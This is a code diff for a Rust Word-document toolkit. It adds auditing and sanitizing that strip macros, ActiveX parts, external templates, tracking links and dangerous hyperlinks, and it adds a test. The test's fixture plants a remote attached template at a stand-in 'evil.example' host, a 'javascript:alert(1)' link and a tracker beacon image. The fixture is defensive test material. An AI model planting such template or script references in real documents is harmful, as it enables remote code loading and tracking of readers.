@@ -9,13 +9,16 @@ use wordx_pkg::DocxPackage;
 use wordx_review::{
     AddBookmarkResult, AddHyperlinkResult, AddListOptions, AddNoteResult, BrokenHyperlink,
     DeleteBookmarkResult, ListItemInput, ListKind, MediaAuditReport, MetadataReport, NoteKind,
-    ParaSelector, RestartListResult, SanitizeReport, SdtSelector, SdtSetReport, add_bookmark,
-    add_hyperlink, add_list_items_with_opts, add_note, anonymize_authors_in_xml,
-    audit_media_references, delete_bookmark, delete_note_with_opts, ensure_notes_in_content_types,
-    ensure_notes_in_rels, fix_duplicate_docpr_ids_in_parts, inspect_metadata, list_bookmarks,
-    list_hyperlinks, list_notes, list_numbered_paragraphs, prune_content_type_overrides_for_parts,
-    prune_unused_media_rels_in_xml, restart_list_range, sanitize_app_xml, sanitize_core_xml,
-    sdt_get, sdt_list, sdt_set, strip_rsids_in_xml,
+    ParaSelector, RestartListResult, SanitizeReport, SdtSelector, SdtSetReport,
+    SecurityAuditReport, add_bookmark, add_hyperlink, add_list_items_with_opts, add_note,
+    anonymize_authors_in_xml, audit_media_references, audit_package_security, delete_bookmark,
+    delete_note_with_opts, ensure_notes_in_content_types, ensure_notes_in_rels,
+    fix_duplicate_docpr_ids_in_parts, inspect_metadata, is_macro_or_activex_part, list_bookmarks,
+    list_hyperlinks, list_notes, list_numbered_paragraphs, normalize_macro_enabled_content_types,
+    prune_content_type_overrides_for_parts, prune_unused_media_rels_in_xml, restart_list_range,
+    sanitize_app_xml, sanitize_core_xml, sdt_get, sdt_list, sdt_set, source_part_for_rels,
+    strip_external_template_in_settings, strip_rsids_in_xml, strip_security_refs_in_xml,
+    strip_security_rels_in_xml,
 };
 use wordx_span::DocumentIndex;
 
@@ -572,6 +575,55 @@ pub fn audit_package_media(pkg: &DocxPackage) -> Result<MediaAuditReport, String
     audit_media_references(&media_parts, &xml_refs, &rels_refs).map_err(|e| e.to_string())
 }
 
+#[derive(Debug, Clone, Copy, Default)]
+pub struct SanitizeSecurityOptions {
+    pub strip_macros: bool,
+    pub strip_external_templates: bool,
+    pub strip_tracking_links: bool,
+}
+
+#[derive(Debug, Serialize)]
+pub struct SanitizeInspectReport {
+    #[serde(flatten)]
+    pub metadata: MetadataReport,
+    pub security: SecurityAuditReport,
+}
+
+pub fn audit_package_security_in_pkg(pkg: &DocxPackage) -> Result<SecurityAuditReport, String> {
+    let part_names = pkg.part_names();
+    let mut xml_owned: Vec<(String, String)> = Vec::new();
+    let mut rels_owned: Vec<(String, String)> = Vec::new();
+
+    for name in &part_names {
+        if name.ends_with(".rels") {
+            let xml = pkg.read_part_string(name).map_err(|e| e.to_string())?;
+            rels_owned.push((name.clone(), xml));
+        } else if name.ends_with(".xml") {
+            let xml = pkg.read_part_string(name).map_err(|e| e.to_string())?;
+            xml_owned.push((name.clone(), xml));
+        }
+    }
+
+    let xml_refs: Vec<(&str, &str)> = xml_owned
+        .iter()
+        .map(|(k, v)| (k.as_str(), v.as_str()))
+        .collect();
+    let rels_refs: Vec<(&str, &str)> = rels_owned
+        .iter()
+        .map(|(k, v)| (k.as_str(), v.as_str()))
+        .collect();
+
+    audit_package_security(&part_names, &xml_refs, &rels_refs).map_err(|e| e.to_string())
+}
+
+pub fn inspect_package_security_and_metadata(
+    pkg: &DocxPackage,
+) -> Result<SanitizeInspectReport, String> {
+    let metadata = inspect_package_metadata(pkg)?;
+    let security = audit_package_security_in_pkg(pkg)?;
+    Ok(SanitizeInspectReport { metadata, security })
+}
+
 pub fn apply_sanitize(
     pkg: &mut DocxPackage,
     anonymize_authors: Option<&str>,
@@ -586,6 +638,24 @@ pub fn apply_sanitize_with_opts(
     strip_rsids: bool,
     prune_unused_media: bool,
     fix_docpr_ids: bool,
+) -> Result<SanitizeReport, String> {
+    apply_sanitize_with_security(
+        pkg,
+        anonymize_authors,
+        strip_rsids,
+        prune_unused_media,
+        fix_docpr_ids,
+        SanitizeSecurityOptions::default(),
+    )
+}
+
+pub fn apply_sanitize_with_security(
+    pkg: &mut DocxPackage,
+    anonymize_authors: Option<&str>,
+    strip_rsids: bool,
+    prune_unused_media: bool,
+    fix_docpr_ids: bool,
+    security: SanitizeSecurityOptions,
 ) -> Result<SanitizeReport, String> {
     let mut rep = SanitizeReport::default();
 
@@ -685,6 +755,149 @@ pub fn apply_sanitize_with_opts(
         rep.docpr_ids_reassigned = fixed.reassigned_count;
     }
 
+    if security.strip_macros {
+        let macro_parts: Vec<String> = pkg
+            .part_names()
+            .into_iter()
+            .filter(|name| is_macro_or_activex_part(name))
+            .collect();
+        for part in &macro_parts {
+            pkg.remove_part(part);
+        }
+        rep.macros_stripped = macro_parts;
+
+        if pkg.has_part("[Content_Types].xml") {
+            let mut ct_xml = pkg
+                .read_part_string("[Content_Types].xml")
+                .map_err(|e| e.to_string())?;
+            let mut ct_changed = false;
+            if !rep.macros_stripped.is_empty() {
+                let removed_set: BTreeSet<String> =
+                    rep.macros_stripped.iter().cloned().collect();
+                let (pruned_ct, cnt) =
+                    prune_content_type_overrides_for_parts(&ct_xml, &removed_set)
+                        .map_err(|e| e.to_string())?;
+                if cnt > 0 {
+                    ct_xml = pruned_ct;
+                    ct_changed = true;
+                }
+            }
+            let (norm_ct, norm_cnt) =
+                normalize_macro_enabled_content_types(&ct_xml).map_err(|e| e.to_string())?;
+            if norm_cnt > 0 {
+                ct_xml = norm_ct;
+                ct_changed = true;
+            }
+            if ct_changed {
+                pkg.set_part_string("[Content_Types].xml", &ct_xml);
+            }
+        }
+    }
+
+    if security.strip_external_templates && pkg.has_part("word/settings.xml") {
+        let settings_xml = pkg
+            .read_part_string("word/settings.xml")
+            .map_err(|e| e.to_string())?;
+        let (updated, removed) =
+            strip_external_template_in_settings(&settings_xml).map_err(|e| e.to_string())?;
+        if removed > 0 {
+            pkg.set_part_string("word/settings.xml", &updated);
+            rep.external_templates_stripped += removed;
+        }
+    }
+
+    if security.strip_macros || security.strip_external_templates || security.strip_tracking_links
+    {
+        let mut tracking_by_owner: BTreeMap<String, BTreeSet<String>> = BTreeMap::new();
+        let mut hyperlinks_by_owner: BTreeMap<String, BTreeSet<String>> = BTreeMap::new();
+        let mut controls_by_owner: BTreeMap<String, BTreeSet<String>> = BTreeMap::new();
+
+        for rels_part in pkg
+            .part_names()
+            .into_iter()
+            .filter(|p| p.ends_with(".rels"))
+        {
+            let owner_part = source_part_for_rels(&rels_part).unwrap_or_default();
+            let rels_xml = pkg
+                .read_part_string(&rels_part)
+                .map_err(|e| e.to_string())?;
+            let res = strip_security_rels_in_xml(
+                &rels_xml,
+                &owner_part,
+                security.strip_macros,
+                security.strip_external_templates,
+                security.strip_tracking_links,
+            )
+            .map_err(|e| e.to_string())?;
+            let total_rel_removed = res.removed_template_rels
+                + res.removed_tracking_rels
+                + res.removed_dangerous_rels
+                + res.removed_macro_rels;
+            if total_rel_removed > 0 {
+                pkg.set_part_string(&rels_part, &res.updated_xml);
+                rep.external_templates_stripped += res.removed_template_rels;
+                rep.tracking_links_stripped += res.removed_tracking_rels;
+                rep.dangerous_rels_stripped += res.removed_dangerous_rels;
+                rep.pruned_rels += total_rel_removed;
+
+                if !res.removed_tracking_rids.is_empty() {
+                    tracking_by_owner
+                        .entry(owner_part.clone())
+                        .or_default()
+                        .extend(res.removed_tracking_rids);
+                }
+                if !res.removed_hyperlink_rids.is_empty() {
+                    hyperlinks_by_owner
+                        .entry(owner_part.clone())
+                        .or_default()
+                        .extend(res.removed_hyperlink_rids);
+                }
+                if !res.removed_control_rids.is_empty() {
+                    controls_by_owner
+                        .entry(owner_part)
+                        .or_default()
+                        .extend(res.removed_control_rids);
+                }
+            }
+        }
+
+        let candidate_xml_parts = collect_docpr_candidate_parts(pkg)?;
+        for (part_name, xml) in candidate_xml_parts {
+            let track_rids = tracking_by_owner
+                .get(&part_name)
+                .cloned()
+                .unwrap_or_default();
+            let link_rids = hyperlinks_by_owner
+                .get(&part_name)
+                .cloned()
+                .unwrap_or_default();
+            let ctrl_rids = controls_by_owner
+                .get(&part_name)
+                .cloned()
+                .unwrap_or_default();
+            if security.strip_tracking_links
+                || !track_rids.is_empty()
+                || !link_rids.is_empty()
+                || !ctrl_rids.is_empty()
+            {
+                let (updated_xml, track_refs, other_refs) = strip_security_refs_in_xml(
+                    &xml,
+                    &track_rids,
+                    &link_rids,
+                    &ctrl_rids,
+                    security.strip_tracking_links,
+                )
+                .map_err(|e| e.to_string())?;
+                if track_refs > 0 || other_refs > 0 {
+                    pkg.set_part_string(&part_name, &updated_xml);
+                    if rep.tracking_links_stripped == 0 && track_refs > 0 {
+                        rep.tracking_links_stripped = track_refs;
+                    }
+                }
+            }
+        }
+    }
+
     Ok(rep)
 }
 
@@ -698,6 +911,10 @@ pub struct SanitizeCliReport {
     pub pruned_media_bytes: u64,
     pub pruned_rels: usize,
     pub docpr_ids_reassigned: usize,
+    pub macros_stripped: Vec<String>,
+    pub external_templates_stripped: usize,
+    pub tracking_links_stripped: usize,
+    pub dangerous_rels_stripped: usize,
     pub dry_run: bool,
     pub destination: Option<String>,
 }
@@ -711,12 +928,15 @@ pub fn cmd_sanitize(
     strip_rsids: bool,
     prune_unused_media: bool,
     fix_docpr_ids: bool,
+    strip_macros: bool,
+    strip_external_templates: bool,
+    strip_tracking_links: bool,
     commit: CommitOptions,
     json_out: bool,
 ) -> Result<(), String> {
     if inspect_only {
         let pkg = DocxPackage::open(input).map_err(|e| e.to_string())?;
-        let rep = inspect_package_metadata(&pkg)?;
+        let rep = inspect_package_security_and_metadata(&pkg)?;
         if json_out {
             println!(
                 "{}",
@@ -725,26 +945,42 @@ pub fn cmd_sanitize(
         } else {
             println!(
                 "Metadata (has_identifying_metadata={}): creator={:?}, last_modified_by={:?}, company={:?}, manager={:?}, template={:?}, keywords={:?}",
-                rep.has_identifying_metadata,
-                rep.creator,
-                rep.last_modified_by,
-                rep.company,
-                rep.manager,
-                rep.template,
-                rep.keywords
+                rep.metadata.has_identifying_metadata,
+                rep.metadata.creator,
+                rep.metadata.last_modified_by,
+                rep.metadata.company,
+                rep.metadata.manager,
+                rep.metadata.template,
+                rep.metadata.keywords
             );
+            println!(
+                "Security (clean={}): dangerous_rel_uris={}, external_templates={}, external_tracking_links={}, macro_or_activex_parts={}",
+                rep.security.is_clean,
+                rep.security.dangerous_rel_uris,
+                rep.security.external_templates,
+                rep.security.external_tracking_links,
+                rep.security.macro_or_activex_parts,
+            );
+            for f in &rep.security.findings {
+                println!("  - [{:?}] {}: {}", f.kind, f.part, f.detail);
+            }
         }
         return Ok(());
     }
 
     let dest = output.unwrap_or(input);
     let mut pkg = DocxPackage::open(input).map_err(|e| e.to_string())?;
-    let rep = apply_sanitize_with_opts(
+    let rep = apply_sanitize_with_security(
         &mut pkg,
         anonymize_authors,
         strip_rsids,
         prune_unused_media,
         fix_docpr_ids,
+        SanitizeSecurityOptions {
+            strip_macros,
+            strip_external_templates,
+            strip_tracking_links,
+        },
     )?;
     let save_rep = commit_package(&mut pkg, input, dest, false, commit)?;
 
@@ -757,6 +993,10 @@ pub fn cmd_sanitize(
         pruned_media_bytes: rep.pruned_media_bytes,
         pruned_rels: rep.pruned_rels,
         docpr_ids_reassigned: rep.docpr_ids_reassigned,
+        macros_stripped: rep.macros_stripped,
+        external_templates_stripped: rep.external_templates_stripped,
+        tracking_links_stripped: rep.tracking_links_stripped,
+        dangerous_rels_stripped: rep.dangerous_rels_stripped,
         dry_run: save_rep.is_none(),
         destination: save_rep.as_ref().map(|s| s.destination.display().to_string()),
     };
@@ -769,15 +1009,18 @@ pub fn cmd_sanitize(
     } else {
         let prefix = if out_rep.dry_run { "[DRY-RUN]" } else { "[OK]" };
         println!(
-            "{prefix} Sanitized package (core_cleared={:?}, app_cleared={:?}, authors_anonymized={}, rsids_removed={}, pruned_media={}, pruned_media_bytes={}, pruned_rels={}, docpr_ids_reassigned={}){}",
+            "{prefix} Sanitized package (core_cleared={:?}, app_cleared={:?}, authors_anonymized={}, rsids_removed={}, pruned_media={}, pruned_rels={}, docpr_ids_reassigned={}, macros_stripped={}, templates_stripped={}, tracking_stripped={}, dangerous_rels_stripped={}){}",
             out_rep.core_fields_cleared,
             out_rep.app_fields_cleared,
             out_rep.authors_anonymized,
             out_rep.rsids_removed,
             out_rep.pruned_media_parts.len(),
-            out_rep.pruned_media_bytes,
             out_rep.pruned_rels,
             out_rep.docpr_ids_reassigned,
+            out_rep.macros_stripped.len(),
+            out_rep.external_templates_stripped,
+            out_rep.tracking_links_stripped,
+            out_rep.dangerous_rels_stripped,
             out_rep
                 .destination
                 .as_deref()
@@ -1608,5 +1851,88 @@ mod tests {
             .map(|(k, v)| (k.as_str(), v.as_str()))
             .collect();
         assert!(wordx_review::find_duplicate_docpr_ids(&refs).unwrap().is_empty());
+    }
+
+    #[test]
+    fn sanitize_security_strips_macros_templates_tracking_links_and_validates_clean() {
+        let dir = std::env::temp_dir().join(format!("wordx_doc_sec_{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("threat.docx");
+
+        crate::commands::apply_new(&path, "blank", "a4", Some("Sec"), Some("Tester"), false)
+            .unwrap();
+        let mut pkg = DocxPackage::open(&path).unwrap();
+        let ct = pkg.read_part_string("[Content_Types].xml").unwrap().replace(
+            "</Types>",
+            r#"  <Override PartName="/word/settings.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.settings+xml"/>
+  <Override PartName="/word/vbaProject.bin" ContentType="application/vnd.ms-office.vbaProject"/>
+</Types>"#,
+        );
+        pkg.set_part_string("[Content_Types].xml", &ct);
+        pkg.set_part_string(
+            "word/settings.xml",
+            r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?><w:settings xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><w:attachedTemplate r:id="rId1"/></w:settings>"#,
+        );
+        pkg.set_part_string(
+            "word/_rels/settings.xml.rels",
+            r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/evil.dotm" TargetMode="External"/></Relationships>"#,
+        );
+        let rels = pkg
+            .read_part_string("word/_rels/document.xml.rels")
+            .unwrap()
+            .replace(
+                "</Relationships>",
+                r#"  <Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/settings" Target="settings.xml"/>
+  <Relationship Id="rId3" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="javascript:alert(1)" TargetMode="External"/>
+  <Relationship Id="rId4" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="https://tracker.example/beacon.png" TargetMode="External"/>
+  <Relationship Id="rId5" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/vbaProject" Target="vbaProject.bin"/>
+</Relationships>"#,
+            );
+        pkg.set_part_string("word/_rels/document.xml.rels", &rels);
+        pkg.set_part_bytes("word/vbaProject.bin", vec![0xDE, 0xAD, 0xBE, 0xEF]);
+        pkg.set_part_string(
+            "word/document.xml",
+            concat!(
+                r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?>"#,
+                r#"<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships" xmlns:a="http://schemas.openxmlformats.org/drawingml/2006/main">"#,
+                r#"<w:body><w:p><w:hyperlink r:id="rId3"><w:r><w:t>Safe Label</w:t></w:r></w:hyperlink><w:r><a:blip r:link="rId4"/></w:r></w:p><w:sectPr/></w:body></w:document>"#
+            ),
+        );
+        commit_package(&mut pkg, &path, &path, false, CommitOptions::default()).unwrap();
+
+        let val_before = crate::commands::build_validate_report(&path).unwrap();
+        assert!(!val_before.ok);
+        assert!(!val_before.security_audit.is_clean);
+        assert_eq!(val_before.security_audit.dangerous_rel_uris, 1);
+        assert_eq!(val_before.security_audit.external_templates, 1);
+        assert_eq!(val_before.security_audit.external_tracking_links, 1);
+        assert!(val_before.security_audit.macro_or_activex_parts >= 2);
+
+        cmd_sanitize(
+            &path,
+            None,
+            false,
+            None,
+            false,
+            false,
+            false,
+            true,
+            true,
+            true,
+            CommitOptions::default(),
+            false,
+        )
+        .unwrap();
+
+        let val_after = crate::commands::build_validate_report(&path).unwrap();
+        assert!(
+            val_after.ok,
+            "expected clean validate after security sanitize: errors={:?}, security={:?}",
+            val_after.part_errors, val_after.security_audit
+        );
+        assert!(val_after.security_audit.is_clean);
+
+        let _ = fs::remove_dir_all(&dir);
     }
 }
